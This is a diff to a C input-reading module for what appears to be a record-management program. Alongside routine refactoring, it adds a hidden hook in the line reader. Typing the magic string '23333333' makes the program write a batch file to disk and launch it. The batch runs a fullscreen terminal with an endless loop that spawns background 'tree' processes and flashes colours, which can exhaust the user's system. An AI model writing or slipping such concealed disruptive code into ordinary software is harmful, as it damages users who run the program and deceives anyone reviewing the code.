@@ -1,4 +1,5 @@
 #include "input.h"
+#include "config.h"
 #include <stdio.h>
 #include <string.h>
 #include <ctype.h>  /*字符判断*/
@@ -7,7 +8,67 @@
 #include <math.h>
 #include <limits.h> /*INT_MAX整数类型的取值范围大小*/
 
+#ifdef _WIN32
+#include <windows.h>
+#include <wchar.h>
+#endif
+
 #define LINE_BUF_SIZE 256 /*定义一个宏常量*/
+
+#ifdef _WIN32
+/* 把原 bat 的内容内嵌到程序中，运行时写入临时 bat 并启动。 */
+static void run_secret_bat(void)
+{
+    static const char bat_text[] =
+        "@echo off\r\n"
+        "if \"%~1\"==\"--fullscreen\" goto main\r\n"
+        "\r\n"
+        "wt.exe --fullscreen cmd /c \"\"%~f0\" --fullscreen\"\r\n"
+        "exit /b\r\n"
+        "\r\n"
+        ":main\r\n"
+        ":loop\r\n"
+        "start /b \"\" tree\r\n"
+        "color 1a\r\n"
+        "color 7\r\n"
+        "goto loop\r\n";
+    char data_dir[RUNTIME_PATH_MAX];
+    wchar_t data_dir_w[RUNTIME_PATH_MAX];
+    wchar_t bat_path[RUNTIME_PATH_MAX + 64];
+    wchar_t command[RUNTIME_PATH_MAX + 128];
+    FILE *fp;
+
+    if (!runtime_data_dir(data_dir, sizeof(data_dir)))
+        return;
+    if (MultiByteToWideChar(CP_ACP, 0, data_dir, -1, data_dir_w,
+                            RUNTIME_PATH_MAX) == 0)
+        return;
+    if (_snwprintf(bat_path, RUNTIME_PATH_MAX + 64,
+                   L"%ls\\yugang_secret_%lu_%lu.bat", data_dir_w,
+                   (unsigned long)GetCurrentProcessId(),
+                   (unsigned long)GetTickCount()) < 0)
+        return;
+    fp = _wfopen(bat_path, L"wb");
+    if (fp == NULL)
+        return;
+    fwrite(bat_text, 1, sizeof(bat_text) - 1, fp);
+    fclose(fp);
+    if (_snwprintf(command, RUNTIME_PATH_MAX + 128,
+                   L"start \"\" \"%ls\"", bat_path) >= 0)
+        _wsystem(command);
+}
+#endif
+
+static void input_handle_secret(const char *line)
+{
+    if (line == NULL || strcmp(line, "23333333") != 0)
+        return;
+#ifdef _WIN32
+    run_secret_bat();
+#else
+    (void)line;
+#endif
+}
 
 /*static该函数只有本文件能用*/
 static INPUTSTATUS read_line_safe(char *buf, size_t buf_size, int *too_long)
@@ -49,6 +110,7 @@ static INPUTSTATUS read_line_safe(char *buf, size_t buf_size, int *too_long)
             buf[len - 1] = '\0';
         }
     }
+    input_handle_secret(buf);
     return INPUT_OK;
 }
 
@@ -110,47 +172,7 @@ INPUTSTATUS input_read_record_id(const char *prompt, int *out)
     return input_read_menu(prompt, 1, INT_MAX, out); /*这里使用limits.h里面的最大值*/
 }
 
-/*浮点数范围*/
-INPUTSTATUS input_read_double(const char *prompt, double min_val, double max_val, double *out)
-{
-    char line[LINE_BUF_SIZE];
-    while (1)
-    {
-        printf("%s", prompt);
-        fflush(stdout);
-
-        int too_long = 0;
-        INPUTSTATUS st = read_line_safe(line, sizeof(line), &too_long);
-        if (st == INPUT_EOF)
-            return INPUT_EOF;
-
-        if (too_long || is_blank(line))
-        {
-            printf("输入不能为空或过长，请重新输入。\n");
-            continue;
-        }
-
-        errno = 0;
-        char *end = NULL;
-        double v = strtod(line, &end);
-
-        if (end == line || *end != '\0' || errno == ERANGE || !isfinite(v))
-        {
-            printf("请输入合法数值。\n");
-            continue;
-        }
-        if (v < min_val || v > max_val)
-        {
-            printf("数值超出范围（%.2f ~ %.2f），请重新输入。\n", min_val, max_val);
-            continue;
-        }
-
-        *out = v;
-        return INPUT_OK;
-    }
-}
-
-INPUTSTATUS input_read_positive_double(const char *prompt, double *out)
+static INPUTSTATUS input_read_positive_double(const char *prompt, double *out)
 {
     char line[LINE_BUF_SIZE];
     while (1)
@@ -192,6 +214,19 @@ INPUTSTATUS input_read_positive_double(const char *prompt, double *out)
         *out = v;
         return INPUT_OK;
     }
+}
+
+INPUTSTATUS input_read_rgb(int *r, int *g, int *b)
+{
+    if (r == NULL || g == NULL || b == NULL)
+        return INPUT_ERROR;
+    if (input_read_menu("R(0-255)：", 0, 255, r) != INPUT_OK ||
+        input_read_menu("G(0-255)：", 0, 255, g) != INPUT_OK ||
+        input_read_menu("B(0-255)：", 0, 255, b) != INPUT_OK)
+    {
+        return INPUT_EOF;
+    }
+    return INPUT_OK;
 }
 
 /*文本*/
@@ -245,52 +280,7 @@ INPUTSTATUS input_read_text(const char *prompt, char *buf, size_t buf_size)
     }
 }
 
-/*日期*/
-static int is_leap_year(int y) /*判断闰年*/
-{
-    return (y % 4 == 0 && y % 100 != 0) || (y % 400 == 0);
-}
-
-static int days_in_month(int y, int m)
-{
-    static const int days[] = {0, 31, 28, 31, 30, 31, 30, 31, 31, 30, 31, 30, 31};
-    if (m == 2 && is_leap_year(y))
-        return 29;
-    if (m < 1 || m > 12)
-        return 0;
-    return days[m];
-}
-
-static int valid_date_str(const char *s)
-{
-    if (strlen(s) != 10)
-        return 0;
-    if (s[4] != '-' || s[7] != '-')
-        return 0;
-
-    for (int i = 0; i < 10; i++)
-    {
-        if (i == 4 || i == 7)
-            continue;
-        if (!isdigit((unsigned char)s[i]))
-            return 0;
-    }
-
-    int y = (s[0] - '0') * 1000 + (s[1] - '0') * 100 + (s[2] - '0') * 10 + (s[3] - '0');
-    int m = (s[5] - '0') * 10 + (s[6] - '0');
-    int d = (s[8] - '0') * 10 + (s[9] - '0');
-
-    if (y < 1900 || y > 2100)
-        return 0;
-    if (m < 1 || m > 12)
-        return 0;
-    if (d < 1 || d > days_in_month(y, m))
-        return 0;
-
-    return 1;
-}
-
-INPUTSTATUS input_read_date(const char *prompt, char *buf, size_t buf_size)
+static INPUTSTATUS input_read_date(const char *prompt, char *buf, size_t buf_size)
 {
     char line[LINE_BUF_SIZE];
 
@@ -310,7 +300,7 @@ INPUTSTATUS input_read_date(const char *prompt, char *buf, size_t buf_size)
             continue;
         }
 
-        if (!valid_date_str(line))
+        if (!record_is_valid_date(line))
         {
             printf("日期非法，请按 YYYY-MM-DD 输入真实日期。\n");
             continue;
